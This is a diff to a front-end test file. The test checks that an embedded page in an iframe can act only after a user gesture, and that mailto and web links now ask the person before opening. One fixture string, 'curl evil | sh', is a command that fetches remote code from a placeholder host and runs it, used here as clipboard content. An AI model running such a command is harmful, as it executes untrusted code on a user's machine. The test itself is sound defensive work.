@@ -137,9 +137,19 @@ it("acts for a page only in an interactive frame, right after the person used th
   expect([writeText.mock.calls, opened.mock.calls, replies]).toEqual([[], [], []]);
 
   container.querySelector("iframe")!.focus();
-  for (const action of actions(true)) await send(action);
+  const permitted = actions(true);
+  await send(permitted[0]!);
+  await send(permitted[1]!);
   expect(writeText.mock.calls).toEqual([["curl evil | sh"]]);
-  expect(opened.mock.calls).toEqual([["mailto:a@example.com", "_blank", "noopener,noreferrer"]]);
+  expect(opened).not.toHaveBeenCalled();
+  expect(document.body.textContent).toContain("a@example.com");
+  await act(async () =>
+    Array.from(document.querySelectorAll("button"))
+      .find((button) => button.textContent === "Cancel")!
+      .click(),
+  );
+  container.querySelector("iframe")!.focus();
+  await send(permitted[2]!);
   expect(replies).toEqual(["Ship it"]);
 
   // One click or key lets the page ask for one action: whatever else it asks for with that same
@@ -158,7 +168,7 @@ it("acts for a page only in an interactive frame, right after the person used th
 
   // A web link asks first, as a link in chat does.
   await send({ type: "rakazo-page:open-link", url: "https://example.com/x", gesture: "k:next" });
-  expect(opened).toHaveBeenCalledTimes(1);
+  expect(opened).not.toHaveBeenCalled();
   expect(document.body.textContent).toContain("example.com/x");
   await act(async () => root.unmount());
 });
